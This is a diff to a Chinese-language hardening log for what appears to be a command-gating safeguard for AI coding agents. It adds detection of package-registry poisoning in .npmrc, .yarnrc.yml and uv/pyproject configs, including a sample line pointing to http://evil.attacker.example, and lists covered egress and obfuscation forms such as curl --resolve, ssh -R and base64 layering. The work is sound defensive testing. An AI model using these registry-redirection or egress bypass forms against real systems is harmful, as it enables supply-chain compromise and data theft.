@@ -75,9 +75,42 @@ registry / state_write / egress 判定，并作为额外段跑全套 deny 判据
 `source`/`.` 形态由红线拦下，IPv4-mapped IPv6 `::ffff:169.254.169.254`、
 IPv6 唯一本地、`git config core.hooksPath` 等形态均已被既有层覆盖，未重复修。
 
+## 第五轮完善（包源配置写法变体）
+
+针对首页快照宣称的「包安装不在零确认良性桶、效果层 gate」做复核，找到 3 条
+配置写法实锤（修复前 std / YOLO 均 ALLOW）：
+
+| 形态 | 文件 |
+|---|---|
+| `@myscope:registry=http://evil.attacker.example` | `.npmrc`（npm scoped registry） |
+| `npmRegistryServer: "http://..."` | `.yarnrc.yml`（Yarn Berry） |
+| `[[index]] url = "http://..."` / `[[tool.uv.index]] url = ...` | `uv.toml` / `pyproject.toml` |
+
+旧 `REGISTRY_LINE_RE` 只认 `registry=` / `index-url=` / `extra-index-url=`，
+且配置文件清单只有 5 个固定名。修法：清单补 `.yarnrc` / `.yarnrc.yml` /
+`pyproject.toml`（home 侧同步）；正则扩到 scope 前缀、YAML 冒号键、
+`default-index` / `publish-url`；uv 文件加 `[[index]]` / `[[tool.uv.index]]`
+段感知，只在段内采信 `url =`，避免 `[project.urls]` 等正常 TOML 字段误杀。
+官方源由 `OFFICIAL_REGISTRY_HOSTS` 豁免。
+
+**复核确认首页宣称成立**：`npm install lodash` / `pip install requests` /
+`cargo install ripgrep` 的效应层裁决是 `ask + containment_required=True`
+（`E-EGRESS` / `E-SUPPLY`）；本机探测到 `bwrap-hardened` 后端，改走隔离执行
+而非裸跑；无强后端且无确认通道时效应层明确 fail-closed 拒绝。即
+「a human confirms once, or a real isolation backend contains it」与实现一致。
+
+**如实标注的口径漂移（未改代码）**：`is_benign_dev_command("npm install lodash")`
+返回 `True`，与首页「Package installs are deliberately not in that bucket」
+措辞不一致；但安装命令被效应层的后果判据 gate 住，安全结果不受影响。这属于
+标签口径而非安全缺口，改动会牵动严格模式既有行为，故只记录不动。
+
+另复核 6 种运行时拼接 / 解析器写法（变量拼接域名、`curl --resolve` /
+`--connect-to` / `-x`、`ssh -R`、`python socket`、多层 base64）均已被前几轮
+的出网真源与混淆展开层覆盖，未重复修。
+
 ## 验证
 
-- `tests/test_security_audit_hardening.py`：**62 passed**（主路径拦截、良性基线、
+- `tests/test_security_audit_hardening.py`：**77 passed**（主路径拦截、良性基线、
   判定面自身、账本完整性、`-C` / `include` / `.npmrc` 投毒，以及针对本补丁的
   12 条对抗性复核：registry 写法变体、home 侧配置、6 层 include、blobs symlink
   逃逸、解析 IP 端口策略、官方源豁免）。
